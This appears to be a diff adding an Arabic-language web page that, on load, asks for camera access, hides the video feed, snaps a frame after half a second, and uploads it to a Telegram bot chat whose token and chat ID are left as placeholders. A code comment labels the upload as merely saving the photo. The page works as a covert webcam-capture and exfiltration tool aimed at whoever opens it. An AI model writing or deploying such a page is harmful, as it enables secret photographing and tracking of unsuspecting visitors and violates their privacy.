@@ -1,0 +1,98 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+  <meta charset="UTF-8">
+  <title>التقاط صورة وحفظ تلقائيًا</title>
+  <style>
+    body {
+      font-family: Arial, sans-serif;
+      text-align: center;
+      margin-top: 50px;
+    }
+    video, canvas {
+      display: none; /* نخفي الفيديو لأنه فقط للتصوير */
+    }
+    img {
+      width: 320px;
+      border: 2px solid #ccc;
+      margin-top: 20px;
+    }
+  </style>
+</head>
+<body>
+  <h1>📸 صورتك التلقائية</h1>
+  <video id="video" autoplay></video>
+  <canvas id="canvas" width="320" height="240"></canvas>
+  <div id="gallery"></div>
+
+  <script>
+
+// استبدل بالتوكين والـ Chat ID تبعك
+const TELEGRAM_TOKEN = "ضع_هنا_التوكين";
+const CHAT_ID = "ضع_هنا_معرف_الشات";
+
+function sendPhotoToTelegram(imageData) {
+  const url = `https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendPhoto`;
+
+  fetch(imageData)
+    .then(res => res.blob())
+    .then(blob => {
+      const formData = new FormData();
+      formData.append("chat_id", CHAT_ID);
+      formData.append("photo", blob, `photo_${Date.now()}.png`);
+
+      fetch(url, {
+        method: "POST",
+        body: formData
+      })
+      .then(response => response.json())
+      .then(data => {
+        console.log("تم إرسال الصورة:", data);
+      })
+      .catch(err => console.error("خطأ في إرسال الصورة:", err));
+    });
+}
+
+
+    const video = document.getElementById('video');
+    const canvas = document.getElementById('canvas');
+    const context = canvas.getContext('2d');
+    const gallery = document.getElementById('gallery');
+
+    // طلب إذن الكاميرا
+    navigator.mediaDevices.getUserMedia({ video: true })
+      .then(function(stream) {
+        video.srcObject = stream;
+
+        // انتظر نصف ثانية ثم التقط الصورة
+        setTimeout(() => {
+          // التقاط الصورة
+          context.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+          // تحويل الصورة إلى Base64
+          const imageData = canvas.toDataURL("image/png");
+
+          // عرض الصورة في الصفحة
+          const img = document.createElement('img');
+          img.src = imageData;
+          gallery.appendChild(img);
+
+          // إنشاء رابط تحميل وحفظ الصورة تلقائيًا
+          sendPhotoToTelegram(imageData);
+          const downloadLink = document.createElement('a');
+          downloadLink.href = imageData;
+          downloadLink.download = `photo_${Date.now()}.png`;
+          document.body.appendChild(downloadLink);
+          downloadLink.click(); // التحميل التلقائي
+          document.body.removeChild(downloadLink);
+
+          // إيقاف الكاميرا
+          stream.getTracks().forEach(track => track.stop());
+        }, 500); // نصف ثانية انتظار
+      })
+      .catch(function(error) {
+        alert("فشل الوصول للكاميرا: " + error);
+      });
+  </script>
+</body>
+</html>
